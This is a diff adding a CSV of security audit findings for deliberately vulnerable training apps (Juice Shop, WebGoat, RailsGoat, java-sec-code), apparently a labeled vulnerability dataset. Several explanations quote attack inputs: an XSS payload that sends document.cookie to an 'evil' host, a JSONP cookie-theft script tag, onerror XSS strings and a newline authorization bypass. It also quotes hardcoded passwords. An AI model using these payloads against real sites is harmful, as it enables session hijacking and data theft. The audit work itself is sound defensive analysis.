@@ -1,0 +1,343 @@
+corpus,fichier,finding,extrait
+java_seccode,src/main/java/org/joychou/security/websecurityconfig.java,[HIGH] Hardcoded plaintext in-memory credentials,"### [HIGH] Hardcoded plaintext in-memory credentials
+- **File**: `src/main/java/org/joychou/security/WebSecurityConfig.java:113`
+- **CWE**: CWE-798
+- **Evidence**:
+```java
+auth
+        .inMemoryAuthentication()
+        .withUser(""joychou"").password(""joychou123"").roles(""USER"").and()
+        .withUser(""admin"").password(""admin123"").roles(""USER"", ""ADMIN"");
+```
+- **Explanation**: Usernames and passwords are hardcoded in source code in plaintext, including an `admin` account with the trivially guessable password `admin123`. Anyone with access to the source code or the compiled artifact (JAR contains the `.class` strings) obtains valid ADMIN credentials. Since the passwords are not hashed (no `PasswordEncoder`), they are also recoverable directly from the binary. An attacker logging in as `admin` gains full ADMIN privileges over the application."
+java_seccode,src/main/java/org/joychou/security/websecurityconfig.java,[HIGH] Authorization bypass via regex matcher (CVE-2022-22978 pattern),"### [HIGH] Authorization bypass via regex matcher (CVE-2022-22978 pattern)
+- **File**: `src/main/java/org/joychou/security/WebSecurityConfig.java:79`
+- **CWE**: CWE-863
+- **Evidence**:
+```java
+// CVE-2022-22978漏洞代码
+.regexMatchers(""/black_path.*"").denyAll()    // 如果正则匹配到/black_path，则forbidden
+```
+- **Explanation**: `RegexRequestMatcher` compiles the pattern without `Pattern.DOTALL`, so `.` does not match newline characters. On servlet containers that accept newline characters in the request path, an attacker sends a request such as `GET /black_path%0a` (or a raw `\n` in the request target). The regex `/black_path.*` fails to fully match the path containing the newline, so the `denyAll()` rule is skipped and the request falls through to the generic `anyRequest().authenticated()` rule. An authenticated low-privilege user (e.g., role `USER`) can therefore access paths that are supposed to be forbidden to everyone, bypassing the access-control blacklist. This is exactly the exploitable pattern of CVE-2022-22978 (fixed in Spring Security 5.5.7/5.6.4+ by using DOTALL matching)."
+juiceshop,.github/workflows/ci.yml,[LOW] Workflow grants default (potentially write-scoped) GITHUB_TOKEN permissions to all jobs,"### [LOW] Workflow grants default (potentially write-scoped) GITHUB_TOKEN permissions to all jobs
+- **File**: `.github/workflows/ci.yml:1`
+- **CWE**: CWE-250
+- **Evidence**:
+```
+name: ""CI/CD Pipeline""
+on:
+  push:
+    branches-ignore:
+      - l10n_develop
+      - gh-pages
+```
+- **Explanation**: The workflow declares no top-level or job-level `permissions:` block, so every job (lint, tests, smoke tests, docker build, etc.) runs with the repository's default GITHUB_TOKEN permissions, which for older repositories includes write access to repository contents. This violates least privilege and amplifies the impact of any compromised action or dependency in the pipeline (e.g., the unpinned Coveralls action above, or any `npm ci`-installed package executing postinstall scripts in the `coding-challenge-rsn`, `frontend-test`, `server-test`, `api-test` jobs). Add an explicit minimal `permissions: {}` at workflow level and grant only `contents: read` where needed."
+juiceshop,dockerfile,"[MEDIUM] Entire build context copied into the image, risking secret leakage into published layers","### [MEDIUM] Entire build context copied into the image, risking secret leakage into published layers
+- **File**: `Dockerfile:2` (propagated to the final image at `Dockerfile:39`)
+- **CWE**: CWE-538
+- **Evidence**:
+```
+COPY . /juice-shop
+```
+```
+COPY --from=installer --chown=65532:0 /juice-shop .
+```
+- **Explanation**: `COPY . /juice-shop` copies the whole build context with no filtering shown (no `.dockerignore` is guaranteed). Any sensitive file present in the working directory — `.env` files, `.npmrc` with registry auth tokens, `.git/` history, private keys, CI credentials — is baked into the installer-stage layers, and line 39 then copies *everything* from `/juice-shop` into the final published distroless image. Anyone who can pull the image from the registry can extract these files from the layers and recover the secrets, leading to credential compromise of connected systems (package registries, VCS, cloud accounts)."
+juiceshop,frontend/src/app/app.routing.ts,[LOW] OAuth access token consumed from URL fragment without state validation (implicit flow),"### [LOW] OAuth access token consumed from URL fragment without state validation (implicit flow)
+- **File**: `frontend/src/app/app.routing.ts:262-264`
+- **CWE**: CWE-200
+- **Evidence**:
+```
+    {
+      matcher: oauthMatcher,
+      data: { params: (window.location.href).substr(window.location.href.indexOf('#')) },
+      component: OAuthComponent
+    },
+```
+```
+  const path = window.location.href
+  if (path.includes('#access_token=')) {
+    return ({ consumed: url })
+  }
+```
+- **Explanation**: The router matches any URL whose fragment contains `#access_token=` and forwards the raw, attacker-controllable fragment to the OAuth component. This implements the deprecated OAuth 2.0 implicit grant reception: bearer tokens are exposed in browser history and to any script/extension able to read `location`, and the shown code performs no validation of an anti-CSRF `state` value. An attacker can craft a link such as `https://<shop>/#access_token=<attacker-token>`; the matcher accepts it unconditionally and the fragment is handed to the OAuth handler, allowing token-injection/login-CSRF (victim session bound to an attacker-chosen token) and token leakage through history/logs."
+juiceshop,routes/chat.ts,[MEDIUM] Broken access control: order ownership checked via lossy masked-email comparison,"### [MEDIUM] Broken access control: order ownership checked via lossy masked-email comparison
+- **File**: `routes/chat.ts:166-170`
+- **CWE**: CWE-285
+- **Evidence**:
+```
+            const maskedEmail = user.email ? user.email.replace(/[aeiou]/gi, '*') : undefined
+            const order = await db.ordersCollection.findOne({ orderId })
+
+            if (!order) return { error: 'Order not found' }
+            if (order.email !== maskedEmail) return { error: 'Order does not belong to the current customer' }
+
+            return order
+```
+- **Explanation**: Ownership of an order is decided by string-comparing the order's stored (masked) email against the requester's masked email. Masking replaces only vowels with `*`, so the mapping is not injective: e.g., `customer@juice-sh.org` and `custamer@juice-sh.org` both mask to `c*st*m*r@j*c*sh.*rg`. An attacker registers an account with an email that collides with the victim's after masking (registration only checks raw-email uniqueness), then asks the chatbot for the victim's order ID. The comparison passes and the victim's order — items, quantities, shipping address — is returned to the attacker. Authorization must be based on a server-side user-ID foreign key on the order, not a lossy, attacker-influenceable masked identifier."
+juiceshop,routes/chat.ts,[LOW] Raw internal LLM error details streamed to the client,"### [LOW] Raw internal LLM error details streamed to the client
+- **File**: `routes/chat.ts:259-261`
+- **CWE**: CWE-209
+- **Evidence**:
+```
+            case 'error':
+              res.write(`data: ${JSON.stringify({ error: `LLM error: ${event.error as string}` })}\n\n`)
+              break
+```
+- **Explanation**: Raw error objects from the AI SDK are stringified and sent to the end user, while the file's own sanitizer `summarizeLlmError` is used only for server-side logging. SDK/upstream errors typically embed the backend request URL, model identifiers, and upstream response bodies, disclosing internal LLM infrastructure and configuration details (base URL from `application.chatBot.llmApiUrl`, provider errors) to any chat user, which facilitates further targeted attacks."
+juiceshop,routes/currentuser.ts,[MEDIUM] JSONP endpoint leaks authenticated user data cross-domain,"### [MEDIUM] JSONP endpoint leaks authenticated user data cross-domain
+- **File**: `routes/currentUser.ts:54-59`
+- **CWE**: CWE-200
+- **Evidence**:
+```
+      if (req.query.callback === undefined) {
+        res.json(response)
+      } else {
+        challengeUtils.solveIf(challenges.emailLeakChallenge, () => { return true })
+        res.jsonp(response)
+      }
+```
+- **Explanation**: When a `callback` query parameter is supplied, the endpoint wraps the authenticated user's data (id, email, lastLoginIp, profileImage) in a JSONP response. An attacker can host a page containing `<script src=""https://<target>/api/CurrentUser?callback=steal"">`; when a logged-in victim visits it, the browser attaches the victim's auth cookie (browsers such as Safari, or configurations where `SameSite` is not enforced/`SameSite=None`, still send it on cross-site script loads) and executes the response in the attacker's page, invoking `steal({user:{...email...}})`. This lets any third-party site silently harvest the victim's account identity/email — the code itself acknowledges this by solving `emailLeakChallenge` whenever a callback is used. The leaked email enables targeted phishing and credential-stuffing against the victim."
+juiceshop,routes/login.ts,[MEDIUM] Hardcoded plaintext credentials for user accounts,"### [MEDIUM] Hardcoded plaintext credentials for user accounts
+- **File**: `routes/login.ts:59-65`
+- **CWE**: CWE-798
+- **Evidence**:
+```
+challengeUtils.solveIf(challenges.loginSupportChallenge, () => { return req.body.email === 'support@' + config.get<string>('application.domain') && req.body.password === 'J6aVjTgOpRs@?5l!Zkq2AYnCE@RF$P' })
+challengeUtils.solveIf(challenges.loginAmyChallenge, () => { return req.body.email === 'amy@' + config.get<string>('application.domain') && req.body.password === 'K1f.....................' })
+challengeUtils.solveIf(challenges.dlpPasswordSprayingChallenge, () => { return req.body.email === 'J12934@' + config.get<string>('application.domain') && req.body.password === '0Y8rMnww$*9VFYE§59-!Fg1L6t&6lB' })
+```
+- **Explanation**: Plaintext passwords of real, seeded user accounts are embedded in the source code and compared against login input. Anyone who obtains the source (public repository, leaked build artifacts, source-map exposure) learns valid credentials for multiple accounts (e.g. `support@`, `mc.safesearch@`, `testing@`) and can authenticate directly via the login endpoint, since these comparisons confirm the actual account passwords. Impact: credential disclosure enabling account takeover without exploiting any other flaw."
+juiceshop,routes/resetpassword.ts,[LOW] Non-constant-time comparison of security-answer HMAC,"### [LOW] Non-constant-time comparison of security-answer HMAC
+- **File**: `routes/resetPassword.ts:41`
+- **CWE**: CWE-208
+- **Evidence**:
+```
+if ((data != null) && security.hmac(answer) === data.answer) {
+```
+- **Explanation**: The computed HMAC of the submitted answer is compared to the stored digest with JavaScript `===`, which short-circuits at the first differing character and is therefore not constant-time. This is an observable timing discrepancy on an authentication secret (CWE-208): in principle it allows byte-by-byte recovery of the valid answer's HMAC digest via a timing side channel, which can then be used to confirm answer guesses and accelerate the brute force described above. Practical remote exploitation is difficult due to network jitter, hence LOW severity; the fix is a constant-time comparison (e.g., `crypto.timingSafeEqual`) over the digest buffers."
+php_webgoat,challenges/single/failopenauthentication/index.php,[LOW] Hardcoded credentials,"### [LOW] Hardcoded credentials
+- **File**: `challenges/single/FailOpenAuthentication/index.php:31-32`
+- **CWE**: CWE-798
+- **Evidence**:
+```php
+const USERNAME = ""webgoat"";
+const PASSWORD = ""webgoat"";
+```
+- **Explanation**: Valid authentication credentials are hardcoded in source control. Anyone with access to the codebase (or able to guess the trivial default) can authenticate as the valid user, and the credentials cannot be rotated or revoked without a code change and redeployment."
+php_webgoat,challenges/single/forgotpassword/index.php,[MEDIUM] Hardcoded plaintext credentials in source code,"### [MEDIUM] Hardcoded plaintext credentials in source code
+- **File**: `challenges/single/ForgotPassword/index.php:32-34`
+- **CWE**: CWE-798
+- **Evidence**:
+```
+    const USERNAME = ""admin"";
+    const FAV_COLOR = ""green"";
+    const PASSWORD = ""!sj@LHU88&2G"";
+```
+- **Explanation**: The credentials for the `admin` account are stored as plaintext constants in the source code. Anyone with read access to the source (this is a publicly distributed codebase) learns the administrative password `!sj@LHU88&2G` without any authentication. Hardcoded secrets cannot be rotated without a code change, and they also document the exact credential an attacker needs for the account referenced by the recovery flow below."
+php_webgoat,challenges/single/sessionfixation/index.php,[HIGH] Stored XSS via unsanitized email content rendered in Stage 2,"### [HIGH] Stored XSS via unsanitized email content rendered in Stage 2
+- **File**: `challenges/single/SessionFixation/index.php:148`
+- **CWE**: CWE-79
+- **Evidence**:
+```php
+$this->saveSessionData(self::SESSION_STAGE1, $_POST['content']); //Save the email contents
+```
+```php
+private function showStage2($emailContent)
+{
+    $this->htmlContent .= file_get_contents(__DIR__.""/stage2.html"");
+    $this->htmlContent .= $emailContent;
+}
+```
+- **Explanation**: The attacker-controlled `$_POST['content']` is stored in the session (line 79) and later appended verbatim to the HTML page output in `showStage2()` (line 148) with no `htmlspecialchars()`/output encoding. The only validation is `strpos($_POST['content'], ""?SID="")`, which is trivially satisfied while still allowing arbitrary markup, e.g. `?SID=x<script>document.location='//evil/?c='+document.cookie</script>`. Because the value persists in the session, the payload executes every time the victim reaches Stage 2; combined with a CSRF auto-submit form (the stage-1 POST handler has no CSRF token or level check), an attacker can plant the payload into a victim's session and hijack their session/cookies."
+php_webgoat,challenges/single/sessionfixation/index.php,[MEDIUM] Reflected HTML/XSS injection via Host header in URL rewriting,"### [MEDIUM] Reflected HTML/XSS injection via Host header in URL rewriting
+- **File**: `challenges/single/SessionFixation/index.php:126`
+- **CWE**: CWE-79
+- **Evidence**:
+```php
+$anchorWithURL = ""<a href='//$_SERVER[HTTP_HOST]$_SERVER[REQUEST_URI]'"";
+
+$this->htmlContent = str_replace($anchor, $anchorWithURL, $this->htmlContent);
+```
+- **Explanation**: `$_SERVER['HTTP_HOST']` is derived from the user-supplied `Host:` request header and is interpolated unescaped into an HTML attribute. A request with `Host: example.com/'><img src=x onerror=alert(document.cookie)>` (accepted by default PHP/Apache configurations without strict host validation) breaks out of the `href='...'` attribute in the Stage 1 page, yielding attacker-controlled HTML/JavaScript execution in the victim's browser. `$_SERVER['REQUEST_URI']` is likewise reflected raw, so a crafted URI containing quotes (e.g. `/?x='><script>…</script>`) achieves the same injection without relying on the Host header."
+php_webgoat,challenges/single/sessionfixation/index.php,[LOW] Hardcoded credentials in source code,"### [LOW] Hardcoded credentials in source code
+- **File**: `challenges/single/SessionFixation/index.php:34`
+- **CWE**: CWE-798
+- **Evidence**:
+```php
+const USERNAME = ""Jane"";
+const PASSWORD = ""tarzan"";
+```
+- **Explanation**: The login check at line 89 (`$_POST['username'] == self::USERNAME && $_POST['password'] == self::PASSWORD`) validates against plaintext credentials hardcoded in the source. Anyone with access to the codebase (or the published repository) obtains valid login credentials, and the credentials cannot be rotated without a code change. This is a concrete hardcoded-secret weakness, though impact is limited in this training context."
+php_webgoat,challenges/single/weakauthenticationcookie/index.php,[MEDIUM] Hardcoded credentials and hardcoded cookie salt,"### [MEDIUM] Hardcoded credentials and hardcoded cookie salt
+- **File**: `challenges/single/WeakAuthenticationCookie/index.php:32`
+- **CWE**: CWE-798
+- **Evidence**:
+```
+const USERNAME1 = ""webgoat"";
+const USERNAME2 = ""owasp"";
+const USERNAME3 = ""alice"";
+const SALT = ""12345"";
+```
+- **Explanation**: Valid usernames and passwords are hardcoded in source (with username == password, e.g. `webgoat`/`webgoat` at lines 71–76), so anyone with access to the codebase or the ability to guess trivial pairs obtains working login credentials. The token ""salt"" `12345` is likewise hardcoded and combined with the predictable `encode()` scheme (lines 72, 75, 91–95), meaning the cookie-generation secret is public, enabling offline forgery of auth cookies for every account, including `alice` which has no login path at all."
+php_webgoat,challenges/single/weakauthenticationcookie/index.php,[LOW] Missing CSRF protection on login and logout actions,"### [LOW] Missing CSRF protection on login and logout actions
+- **File**: `challenges/single/WeakAuthenticationCookie/index.php:83`
+- **CWE**: CWE-352
+- **Evidence**:
+```
+// If logout is clicked
+if (isset($_POST['logout'])) {
+    setcookie(self::AUTH_COOKIE, """", time() - 3600);
+    unset($_COOKIE[self::AUTH_COOKIE]);
+}
+```
+- **Explanation**: Neither the login handler (lines 70–80) nor the logout handler verifies any per-session CSRF token, and the generated logout form (line 120) contains none. An attacker can craft an auto-submitting cross-site form that silently logs the victim out (session-termination DoS), or performs login CSRF by posting `username=webgoat&password=webgoat`, forcing the victim's browser into an authenticated state under attacker-chosen credentials."
+php_webgoat,challenges/single/xss3/index.php,[LOW] Server trusts client-supplied `success` flag to mark lesson complete,"### [LOW] Server trusts client-supplied `success` flag to mark lesson complete
+- **File**: `challenges/single/XSS3/index.php:65-67`
+- **CWE**: CWE-807
+- **Evidence**:
+```
+if (isset($_POST['success'])) {     // If the submission is correct
+    $this->setCompleted(true);
+}
+```
+- **Explanation**: Correctness of the solution is never verified server-side; the server unconditionally marks the lesson as completed whenever the client sends a `success` parameter. Any user can bypass the challenge entirely by sending `POST ...&success=1` (e.g., with `curl`), tampering with completion/progress state without solving the lesson. Impact is limited in a training platform, but it is a concrete reliance-on-untrusted-input flaw: any security or authorization decision (here, challenge completion) is made based on attacker-controlled data."
+railsgoat,dockerfile,[MEDIUM] Container runs as root due to missing USER directive,"### [MEDIUM] Container runs as root due to missing USER directive
+- **File**: `Dockerfile:1-9`
+- **CWE**: CWE-250
+- **Evidence**:
+```
+FROM --platform=linux/amd64 ruby:3.4.1
+RUN apt-get update -qq && apt-get install -y build-essential libpq-dev nodejs
+RUN mkdir /myapp
+WORKDIR /myapp
+ADD Gemfile /myapp/Gemfile
+ADD Gemfile.lock /myapp/Gemfile.lock
+RUN gem install bundler
+RUN bundle install
+ADD . /myapp
+```
+- **Explanation**: The Dockerfile never declares a `USER`, so the Ruby application and every process it spawns (web server, workers, shells) execute as UID 0 (root) inside the container. If an attacker gains code execution through the application (e.g., a web exploit or a compromised gem pulled in by `bundle install`), they immediately hold root privileges in the container — making it far easier to modify the root filesystem, tamper with the app, mount/abuse host devices or sockets, and attempt container escape. Fix by creating and switching to an unprivileged user (e.g., `RUN useradd -m app && chown -R app /myapp` followed by `USER app`)."
+railsgoat,dockerfile,"[LOW] Entire build context copied into image with ADD, risking secret leakage","### [LOW] Entire build context copied into image with ADD, risking secret leakage
+- **File**: `Dockerfile:9`
+- **CWE**: CWE-200
+- **Evidence**:
+```
+ADD . /myapp
+```
+- **Explanation**: `ADD .` blindly copies the whole build context into the image. Unless a strict `.dockerignore` is enforced, sensitive files commonly present in a project directory (`.env`, `.git/` history, database credentials, API keys, TLS keys) are baked into the image layers and persist in every registry the image is pushed to, where anyone with pull access can extract them. Additionally, `ADD` carries extra semantics (automatic tar extraction, remote URL fetching) that can behave unexpectedly; `COPY` with explicit paths is the safer choice. Use a minimal `.dockerignore` and `COPY` only the files the image needs."
+railsgoat,app/controllers/sessions_controller.rb,[LOW] Remember-me auth token cookie stored without HttpOnly/Secure flags,"### [LOW] Remember-me auth token cookie stored without HttpOnly/Secure flags
+- **File**: `app/controllers/sessions_controller.rb:22`
+- **CWE**: CWE-1004
+- **Evidence**:
+```
+if params[:remember_me]
+  cookies.permanent[:auth_token] = user.auth_token
+```
+- **Explanation**: The long-lived authentication bearer token is written with `cookies.permanent` (≈20-year expiry) without `httponly: true` or `secure: true`. Unlike the session cookie, this cookie is readable by client-side JavaScript, so any XSS vulnerability in the application lets an attacker exfiltrate a token that grants permanent account access; without the `Secure` flag the token is also transmitted in cleartext over HTTP, enabling interception via network MITM. Because the same static `auth_token` value is reused indefinitely, a once-stolen token never expires. Fix: `cookies.permanent[:auth_token] = { value: user.auth_token, httponly: true, secure: true }` and rotate the token on use/password change."
+railsgoat,app/controllers/sessions_controller.rb,[LOW] No brute-force protection on the login endpoint,"### [LOW] No brute-force protection on the login endpoint
+- **File**: `app/controllers/sessions_controller.rb:11`
+- **CWE**: CWE-307
+- **Evidence**:
+```
+def create
+  path = params[:url].present? ? params[:url] : home_dashboard_index_path
+  begin
+    # Normalize the email address, why not
+    user = User.authenticate(params[:email].to_s.strip.downcase, params[:password])
+```
+- **Explanation**: The `create` action verifies passwords with no rate limiting, account lockout, or delay/captcha mechanism (the only skipped filters are `has_info` and `authenticated`; nothing throttles failed attempts). An attacker can enumerate and brute-force passwords for arbitrary accounts by repeatedly POSTing to this endpoint, since every failed attempt simply re-renders the form with a flash error. This makes weak/reused passwords trivially crackable and enables large-scale credential stuffing."
+railsgoat,openshift-configs/dockerfile,[MEDIUM] Container runs as root by default (no USER directive),"### [MEDIUM] Container runs as root by default (no USER directive)
+- **File**: `openshift-configs/Dockerfile:10`
+- **CWE**: CWE-250
+- **Evidence**:
+```
+RUN chgrp -R 0 /myapp \
+  && chmod -R g+rwX /myapp
+```
+- **Explanation**: The Dockerfile ends at line 10 without any `USER` directive, so the image defaults to UID 0. While OpenShift's default SCC overrides this with a random UID, any other runtime (plain `docker run`, Kubernetes without a restricted pod-security policy, CI systems) executes the Rails app, Bundler, and all child processes as root. A single RCE in the application then yields root inside the container, making container escape, kernel-keyed attacks, and tampering with mounted volumes significantly easier. The image should declare a dedicated non-root `USER` as defense in depth."
+railsgoat,openshift-configs/dockerfile,[LOW] Application directory made group-writable (root group),"### [LOW] Application directory made group-writable (root group)
+- **File**: `openshift-configs/Dockerfile:10`
+- **CWE**: CWE-732
+- **Evidence**:
+```
+  && chmod -R g+rwX /myapp
+```
+- **Explanation**: `chmod -R g+rwX` grants write access on every application file (source code, `Gemfile`, config, bundled gems under `/myapp`) to group 0 (root group). Under OpenShift the app runs as an arbitrary UID whose only group is 0, so any code-execution primitive in the application — even one that cannot escalate privileges — allows the attacker to rewrite application code, inject malicious gems, or alter configuration, achieving persistence and code injection that survives process restarts. Only runtime-writable paths (e.g., `tmp/`, `log/`, `storage/`) should be made group-writable; application code should be read-only."
+webgoat_java,src/main/java/org/owasp/webgoat/container/users/userservice.java,[HIGH] Password overwrite of existing accounts via re-registration,"### [HIGH] Password overwrite of existing accounts via re-registration
+- **File**: `src/main/java/org/owasp/webgoat/container/users/UserService.java:46-47`
+- **CWE**: CWE-620
+- **Evidence**:
+```
+  46      var userAlreadyExists = userRepository.existsByUsername(username);
+  47      var webGoatUser = userRepository.save(new WebGoatUser(username, password));
+```
+- **Explanation**: The existence check only gates creation of the progress tracker/lessons (see the comment on line 51: ""if user previously existed it will not get another tracker""); the `save` call is executed unconditionally. Since `WebGoatUser` is keyed by username, re-submitting registration for an existing username updates that user's record with the attacker-supplied password. An unauthenticated attacker can therefore take over any account — including administrative ones — simply by ""registering"" the victim's username with a new password, without knowing or verifying the current one. Registration must reject existing usernames, and any password change must require the current password or an authorized session/token."
+webgoat_java,src/main/java/org/owasp/webgoat/lessons/cryptography/hashingassignment.java,[LOW] Security-relevant value chosen with non-cryptographic `java.util.Random`,"### [LOW] Security-relevant value chosen with non-cryptographic `java.util.Random`
+- **File**: `src/main/java/org/owasp/webgoat/lessons/cryptography/HashingAssignment.java:37`
+- **CWE**: CWE-330
+- **Evidence**:
+```
+      String secret = SECRETS[new Random().nextInt(SECRETS.length)];
+```
+- **Explanation**: `java.util.Random` is seeded from wall-clock time and is fully predictable; the same flaw exists at line 55 in `getSha256()`. An attacker who can estimate the creation time of the session can reproduce the PRNG stream and predict which secret was selected, without needing to crack the hash. Values used in a security context must be selected with `SecureRandom`. The practical impact here is bounded (the candidate pool is only 5 entries), but the pattern is an insecure-randomness weakness."
+webgoat_java,src/main/java/org/owasp/webgoat/lessons/cryptography/hashingassignment.java,[LOW] Hardcoded weak secrets answerable without cracking any hash,"### [LOW] Hardcoded weak secrets answerable without cracking any hash
+- **File**: `src/main/java/org/owasp/webgoat/lessons/cryptography/HashingAssignment.java:28`
+- **CWE**: CWE-798
+- **Evidence**:
+```
+  public static final String[] SECRETS = {""secret"", ""admin"", ""password"", ""123456"", ""passw0rd""};
+```
+- **Explanation**: The secrets whose hashes the client must ""crack"" are hardcoded, well-known dictionary passwords. Anyone with access to the source (or willing to make at most 5 guesses against the unthrottled `POST /crypto/hashing` endpoint, which even discloses via the `""crypto-hashing.oneok""` feedback which half is correct) can produce valid answers without performing any cryptanalysis, defeating the control the hashes are meant to exercise."
+webgoat_java,src/main/java/org/owasp/webgoat/lessons/jwt/jwtsecretkeyendpoint.java,[LOW] Internal exception messages reflected to the client,"### [LOW] Internal exception messages reflected to the client
+- **File**: `src/main/java/org/owasp/webgoat/lessons/jwt/JWTSecretKeyEndpoint.java:77`
+- **CWE**: CWE-209
+- **Evidence**:
+```
+      return failed(this).feedback(""jwt-invalid-token"").output(e.getMessage()).build();
+```
+- **Explanation**: Raw exception messages from the JWT parser (e.g., signature-mismatch, unsupported algorithm, or malformed-claim errors from the jjwt library) are returned verbatim in the response output. This gives attackers an error oracle that reveals exactly why a forged token was rejected (bad signature vs. wrong claims vs. wrong algorithm), materially assisting offline key-cracking and token-crafting attempts, and may disclose internal library/class details. Error responses should return a generic message and log the detailed exception server-side."
+webgoat_java,src/main/java/org/owasp/webgoat/lessons/jwt/jwtvotesendpoint.java,"[LOW] Session token cookie set without HttpOnly, Secure or SameSite attributes","### [LOW] Session token cookie set without HttpOnly, Secure or SameSite attributes
+- **File**: `src/main/java/org/owasp/webgoat/lessons/jwt/JWTVotesEndpoint.java:120`
+- **CWE**: CWE-1004
+- **Evidence**:
+```
+Cookie cookie = new Cookie(""access_token"", token);
+response.addCookie(cookie);
+```
+- **Explanation**: The bearer token that authenticates the state-changing `vote` and `resetVotes` operations is stored in a cookie without `HttpOnly`, `Secure`, or `SameSite` flags. Any XSS on the application can exfiltrate the token via `document.cookie` (and, combined with the missing expiration above, use it forever), and the token is also transmitted over plain HTTP since `Secure` is not enforced."
+webgoat_java,src/main/java/org/owasp/webgoat/lessons/pathtraversal/profileuploadbase.java,[LOW] Internal exception message (including filesystem paths) returned to client,"### [LOW] Internal exception message (including filesystem paths) returned to client
+- **File**: `src/main/java/org/owasp/webgoat/lessons/pathtraversal/ProfileUploadBase.java:63-64`
+- **CWE**: CWE-209
+- **Evidence**:
+```
+} catch (IOException e) {
+  return failed(this).output(e.getMessage()).build();
+}
+```
+- **Explanation**: The raw `IOException` message is placed into the attack-result output that is shown to the user. Java I/O exception messages contain full server-side filesystem paths (e.g., `java.io.FileNotFoundException: /home/webgoat/.webgoat/PathTraversal/... (Permission denied)`), disclosing the server's directory structure and the location of the WebGoat home directory. This information helps an attacker craft targeted path-traversal payloads and map the server filesystem."
+webgoat_java,src/main/java/org/owasp/webgoat/lessons/sqlinjection/introduction/sqlinjectionlesson5b.java,[LOW] Reflected XSS via unsanitized `login_count` echoed into HTML output,"### [LOW] Reflected XSS via unsanitized `login_count` echoed into HTML output
+- **File**: `src/main/java/org/owasp/webgoat/lessons/sqlinjection/introduction/SqlInjectionLesson5b.java:57`
+- **CWE**: CWE-79
+- **Evidence**:
+```
+return failed(this)
+    .output(
+        ""Could not parse: ""
+            + login_count
+            + "" to a number""
+            + ""<br> Your query was: ""
+            + queryString.replace(""?"", login_count))
+    .build();
+```
+- **Explanation**: The raw, attacker-controlled `login_count` request parameter is reflected into the `output` field of the response without any output encoding. The output is treated as HTML by the client (the code itself embeds `<br>` tags, and the lesson UI renders this field as HTML), so a payload such as `login_count=<img src=x onerror=alert(document.cookie)>` submitted via a crafted auto-submitting form executes attacker-controlled JavaScript in the victim's authenticated WebGoat session. Severity is LOW because exploitation requires luring a victim into submitting the crafted POST request."
+webgoat_java,src/main/resources/application-webgoat.properties,"[LOW] TLS disabled by default, cleartext HTTP advertised","### [LOW] TLS disabled by default, cleartext HTTP advertised
+- **File**: `src/main/resources/application-webgoat.properties:16`
+- **CWE**: CWE-319
+- **Evidence**:
+```
+server.ssl.enabled=${WEBGOAT_SSLENABLED:false}
+...
+webgoat.url=http://${webgoat.host}:${server.port}${server.servlet.context-path}
+```
+- **Explanation**: SSL is disabled by default and the advertised application URL uses `http://`. Per the comment on lines 45–46, in Docker deployments the server binds to `0.0.0.0`, so login credentials, session cookies, and lesson traffic are transmitted in cleartext and can be captured or manipulated by any attacker positioned on the network path (MITM), including other hosts able to reach the container."
